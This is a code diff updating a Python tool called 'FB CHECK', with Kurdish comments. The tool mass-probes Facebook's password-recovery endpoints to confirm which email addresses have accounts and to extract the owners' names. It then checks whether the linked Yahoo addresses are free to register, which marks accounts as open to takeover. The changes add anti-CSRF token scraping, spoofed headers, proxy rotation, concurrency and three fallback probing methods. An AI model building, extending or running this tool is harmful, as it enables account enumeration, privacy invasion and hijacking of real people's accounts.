@@ -8,7 +8,7 @@
  ██║      ██████╔╝  ╚██████╗ ██║  ██║ ███████╗ ╚██████╗ ██║  ██╗
  ╚═╝      ╚═════╝    ╚═════╝ ╚═╝  ╚═╝ ╚══════╝  ╚═════╝ ╚═╝  ╚═╝
 
- FB CHECK v3.0 — دیباگ + چاپی هەموو ئیمەیلەکان
+ FB CHECK v3.1 — سێشن + lsd + سێ ڕێگا
 """
 from __future__ import annotations
 
@@ -17,6 +17,7 @@ import asyncio
 import json
 import os
 import random
+import re
 import string
 import sys
 import time
@@ -24,7 +25,7 @@ from urllib.parse import quote
 
 import httpx
 
-VERSION = "3.0"
+VERSION = "3.1"
 UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
       "(KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36")
 
@@ -46,7 +47,8 @@ C = {"c": "\033[96m", "m": "\033[95m", "g": "\033[92m",
 
 STATS = {"checked": 0, "dead": 0, "live": 0, "hit": 0, "error": 0, "_last": 0}
 LOCK: asyncio.Lock
-POOL: list[httpx.AsyncClient] = []
+POOL: list[dict] = []
+LSD_RE = re.compile(r'"LSD",\[\],\{"token":"([^"]+)"')
 
 
 def banner(cfg, total):
@@ -62,12 +64,10 @@ def banner(cfg, total):
           f"  {C['d']}·{C['x']} conc {C['g']}{cfg.concurrency}{C['x']}"
           f"  {C['d']}·{C['x']} {C['g']}{total}{C['x']} targets"
           f"  {C['d']}·{C['x']} pool {C['g']}{len(POOL)}{C['x']}")
-    if cfg.debug:
-        print(f"  {C['y']}DEBUG ON{C['x']}")
     print()
 
 
-def pick() -> httpx.AsyncClient:
+def pick() -> dict:
     return random.choice(POOL)
 
 
@@ -79,13 +79,125 @@ def gen_email() -> str:
     return f"{base.lower()}@{random.choice(YAHOO_DOMAINS)}"
 
 
-def dbg(cfg, tag: str, r):
+def dbg(cfg, tag, r):
     if cfg.debug:
-        snippet = " ".join(r.text.split())[:160]
-        sys.stdout.write(f"\r{C['d']}[dbg {tag} {r.status_code}] {snippet}{C['x']}\n")
+        s = " ".join(r.text.split())[:150]
+        sys.stdout.write(f"\r{C['d']}[dbg {tag} {r.status_code}] {s}{C['x']}\n")
 
 
-def parse_yahoo(t: str) -> str:
+def make_client(proxy, cfg):
+    return httpx.AsyncClient(
+        proxy=proxy, http2=not cfg.http1, trust_env=False,
+        follow_redirects=True,
+        timeout=httpx.Timeout(cfg.timeout, connect=cfg.timeout),
+        limits=httpx.Limits(max_connections=None, max_keepalive_connections=None),
+        headers={"User-Agent": UA, "Accept-Language": "en-US,en;q=0.9",
+                 "Accept": "text/html,application/json;q=0.9,*/*;q=0.8",
+                 "sec-fetch-mode": "navigate", "sec-fetch-site": "same-origin"})
+
+
+async def warm(entry: dict, cfg) -> bool:
+    """کوکی + lsd بۆ یەک کلاینت"""
+    c = entry["c"]
+    for _ in range(2):
+        try:
+            r = await c.get("https://www.facebook.com/login/identify/?ctx=recover")
+            m = LSD_RE.search(r.text)
+            if m:
+                entry["lsd"] = m.group(1)
+                return True
+            await asyncio.sleep(1)
+        except (httpx.HTTPError, asyncio.TimeoutError) as e:
+            if cfg.debug:
+                sys.stdout.write(f"\r{C['d']}[dbg warm EXC] {e!r}{C['x']}\n")
+            await asyncio.sleep(1)
+    return False
+
+
+async def fb_ajax(email, cfg):
+    e = pick()
+    if not e["lsd"]:
+        return "UNKNOWN", ""
+    hdr = {"X-Requested-With": "XMLHttpRequest",
+           "Origin": "https://www.facebook.com",
+           "Content-Type": "application/x-www-form-urlencoded",
+           "Referer": "https://www.facebook.com/login/identify/?ctx=recover"}
+    data = {"email": email, "did": str(random.randint(10**18, 10**19)),
+            "lsd": e["lsd"], "ctx": "recover", "search_type": "email"}
+    try:
+        r = await e["c"].post(
+            "https://www.facebook.com/ajax/login/help/identify.php?ctx=recover",
+            data=data, headers=hdr)
+        dbg(cfg, "fb1", r)
+        body = r.text.replace("for (;;);", "")
+        comp = body.replace(" ", "")
+        if '"status":"OK"' in comp:
+            try:
+                name = json.loads(body).get("name") or ""
+            except Exception:
+                name = ""
+            return "FOUND", name
+        if '"error"' in comp:
+            return "NOTFOUND", ""
+    except (httpx.HTTPError, asyncio.TimeoutError) as exc:
+        if cfg.debug:
+            sys.stdout.write(f"\r{C['d']}[dbg fb1 EXC] {exc!r}{C['x']}\n")
+    return "UNKNOWN", ""
+
+
+async def fb_html(email, cfg):
+    e = pick()
+    url = (f"https://www.facebook.com/login/identify/"
+           f"?ctx=recover&email={quote(email)}&search_type=email")
+    try:
+        r = await e["c"].get(url, headers={"Referer": "https://www.facebook.com/"})
+        dbg(cfg, "fb2", r)
+        t = r.text
+        low = t.lower()
+        if "couldn't find" in low or "no results" in low or "didn't match" in low:
+            return "NOTFOUND", ""
+        if '"name":"' in t:
+            try:
+                name = t.split('"name":"', 1)[1].split('"', 1)[0]
+            except Exception:
+                name = ""
+            return "FOUND", name
+    except (httpx.HTTPError, asyncio.TimeoutError) as exc:
+        if cfg.debug:
+            sys.stdout.write(f"\r{C['d']}[dbg fb2 EXC] {exc!r}{C['x']}\n")
+    return "UNKNOWN", ""
+
+
+async def fb_mbasic(email, cfg):
+    e = pick()
+    url = (f"https://mbasic.facebook.com/login/identify/"
+           f"?ctx=recover&email={quote(email)}&search_type=email")
+    try:
+        r = await e["c"].get(url)
+        dbg(cfg, "fb3", r)
+        t = r.text
+        low = t.lower()
+        if "couldn't find" in low or "no results" in low or "didn't match" in low:
+            return "NOTFOUND", ""
+        if 'name="email"' in low and ("is this you" in low or "continue" in low):
+            return "FOUND", ""
+        if "login" in low and "@" in t:
+            return "FOUND", ""
+    except (httpx.HTTPError, asyncio.TimeoutError) as exc:
+        if cfg.debug:
+            sys.stdout.write(f"\r{C['d']}[dbg fb3 EXC] {exc!r}{C['x']}\n")
+    return "UNKNOWN", ""
+
+
+async def fb_check(email, cfg):
+    for fn in (fb_ajax, fb_html, fb_mbasic):
+        st, name = await fn(email, cfg)
+        if st != "UNKNOWN":
+            return st, name
+    return "UNKNOWN", ""
+
+
+def parse_yahoo(t):
     if "IDENTIFIER_EXISTS" in t or "IDENTIFIER_TAKEN" in t:
         return "EXISTS"
     if "IDENTIFIER_INVALID" in t or '"valid":true' in t.replace(" ", ""):
@@ -95,86 +207,30 @@ def parse_yahoo(t: str) -> str:
     return "UNKNOWN"
 
 
-async def yahoo_check(email: str, cfg) -> str:
-    """EXISTS | FREE | UNKNOWN"""
-    url = "https://login.yahoo.com/account/module/create?validateField=userId"
-    data = {"userId": email, "specId": "yidReg", "validateField": "userId"}
+async def yahoo_check(email, cfg):
+    e = pick()
+    hdr = {"Origin": "https://login.yahoo.com",
+           "Referer": "https://login.yahoo.com/account/create"}
     for i in range(cfg.retries + 1):
         try:
-            r = await pick().post(url, data=data)
-            dbg(cfg, "yh1", r)
-            st = parse_yahoo(r.text)
-            if st != "UNKNOWN":
-                return st
-            r = await pick().get(
-                f"https://login.yahoo.com/account/module/create"
-                f"?validateField=userId&userId={quote(email)}&specId=yidReg")
-            dbg(cfg, "yh2", r)
+            r = await e["c"].post(
+                "https://login.yahoo.com/account/module/create?validateField=userId",
+                data={"userId": email, "specId": "yidReg", "validateField": "userId"},
+                headers=hdr)
+            dbg(cfg, "yh", r)
             st = parse_yahoo(r.text)
             if st != "UNKNOWN":
                 return st
             return "UNKNOWN"
-        except (httpx.HTTPError, asyncio.TimeoutError) as e:
+        except (httpx.HTTPError, asyncio.TimeoutError) as exc:
             if cfg.debug:
-                sys.stdout.write(f"\r{C['d']}[dbg yh EXC] {e!r}{C['x']}\n")
+                sys.stdout.write(f"\r{C['d']}[dbg yh EXC] {exc!r}{C['x']}\n")
             if i == cfg.retries:
                 return "UNKNOWN"
     return "UNKNOWN"
 
 
-async def fb_check(email: str, cfg):
-    """(FOUND|NOTFOUND|UNKNOWN, name)"""
-    hdr = {"X-Requested-With": "XMLHttpRequest",
-           "Referer": "https://www.facebook.com/login/identify/?ctx=recover"}
-
-    # ڕێگای 1: ئێندپۆینتی ajax
-    for i in range(cfg.retries + 1):
-        try:
-            r = await pick().post(
-                "https://www.facebook.com/ajax/login/help/identify.php?ctx=recover",
-                data={"email": email, "did": "0", "ctx": "recover"}, headers=hdr)
-            dbg(cfg, "fb1", r)
-            body = r.text.replace("for (;;);", "")
-            comp = body.replace(" ", "")
-            if '"status":"OK"' in comp:
-                try:
-                    name = json.loads(body).get("name") or ""
-                except Exception:
-                    name = ""
-                return "FOUND", name
-            if '"error"' in comp:
-                return "NOTFOUND", ""
-            break
-        except (httpx.HTTPError, asyncio.TimeoutError) as e:
-            if cfg.debug:
-                sys.stdout.write(f"\r{C['d']}[dbg fb1 EXC] {e!r}{C['x']}\n")
-            if i == cfg.retries:
-                break
-
-    # ڕێگای 2: لاپەڕەی HTML
-    try:
-        r = await pick().get(
-            f"https://www.facebook.com/login/identify/"
-            f"?ctx=recover&email={quote(email)}&search_type=email")
-        dbg(cfg, "fb2", r)
-        t = r.text
-        low = t.lower()
-        if "no results" in low or "couldn't find" in low or "didn't match" in low:
-            return "NOTFOUND", ""
-        if '"name":"' in t:
-            try:
-                name = t.split('"name":"', 1)[1].split('"', 1)[0]
-            except Exception:
-                name = ""
-            return "FOUND", name
-    except (httpx.HTTPError, asyncio.TimeoutError) as e:
-        if cfg.debug:
-            sys.stdout.write(f"\r{C['d']}[dbg fb2 EXC] {e!r}{C['x']}\n")
-
-    return "UNKNOWN", ""
-
-
-async def handle(raw: str, cfg, out, sem):
+async def handle(raw, cfg, out, sem):
     raw = raw.strip()
     if not raw or raw.startswith("#") or "@" not in raw:
         return
@@ -220,7 +276,7 @@ async def handle(raw: str, cfg, out, sem):
             await asyncio.sleep(random.uniform(*cfg.delay))
 
 
-async def progress(stop: asyncio.Event):
+async def progress(stop):
     while not stop.is_set():
         await asyncio.sleep(1)
         rate = STATS["checked"] - STATS["_last"]
@@ -232,16 +288,6 @@ async def progress(stop: asyncio.Event):
             f"  dead {C['d']}{STATS['dead']}{C['x']}"
             f"  ??? {C['y']}{STATS['error']}{C['x']}   ")
         sys.stdout.flush()
-
-
-def make_client(proxy, cfg):
-    return httpx.AsyncClient(
-        proxy=proxy, http2=not cfg.http1, trust_env=False,
-        follow_redirects=True,
-        timeout=httpx.Timeout(cfg.timeout, connect=cfg.timeout),
-        limits=httpx.Limits(max_connections=None, max_keepalive_connections=None),
-        headers={"User-Agent": UA, "Accept-Language": "en-US,en;q=0.9",
-                 "Accept": "text/html,application/json;q=0.9,*/*;q=0.8"})
 
 
 async def run(args):
@@ -256,10 +302,15 @@ async def run(args):
     if not targets:
         sys.exit("هیچ ئامانجێک نییە — -c یان -g بدە")
 
-    POOL.extend(make_client(p, args) for p in (args.proxies or [None]))
+    POOL.extend({"c": make_client(p, args), "lsd": None}
+                for p in (args.proxies or [None]))
 
     if not args.no_logo:
         banner(args, len(targets))
+
+    sys.stdout.write(f"{C['d']}[*] warming {len(POOL)} session(s)...{C['x']}\n")
+    oks = await asyncio.gather(*(warm(e, args) for e in POOL))
+    sys.stdout.write(f"{C['d']}[*] sessions ready: {sum(oks)}/{len(POOL)}{C['x']}\n\n")
 
     out = {k: open(os.path.join(args.outdir, f"{k}.txt"), "a", encoding="utf-8")
            for k in ("hit", "live", "dead", "unknown")}
@@ -273,8 +324,8 @@ async def run(args):
     finally:
         stop.set()
         await prog
-        for c in POOL:
-            await c.aclose()
+        for e in POOL:
+            await e["c"].aclose()
         for f in out.values():
             f.close()
 
@@ -289,11 +340,11 @@ def main():
     ap = argparse.ArgumentParser(prog="fb_check")
     ap.add_argument("-c", "--combo")
     ap.add_argument("-g", "--generate", type=int, default=0)
-    ap.add_argument("--concurrency", type=int, default=50)
+    ap.add_argument("--concurrency", type=int, default=20)
     ap.add_argument("-p", "--proxy-file")
-    ap.add_argument("--only-fb", action="store_true", help="Yahoo پەڕاندە")
+    ap.add_argument("--only-fb", action="store_true")
     ap.add_argument("--delay", nargs=2, type=float, metavar=("MIN", "MAX"))
-    ap.add_argument("--timeout", type=float, default=15)
+    ap.add_argument("--timeout", type=float, default=20)
     ap.add_argument("--retries", type=int, default=1)
     ap.add_argument("-o", "--outdir", default=".")
     ap.add_argument("--no-logo", action="store_true")
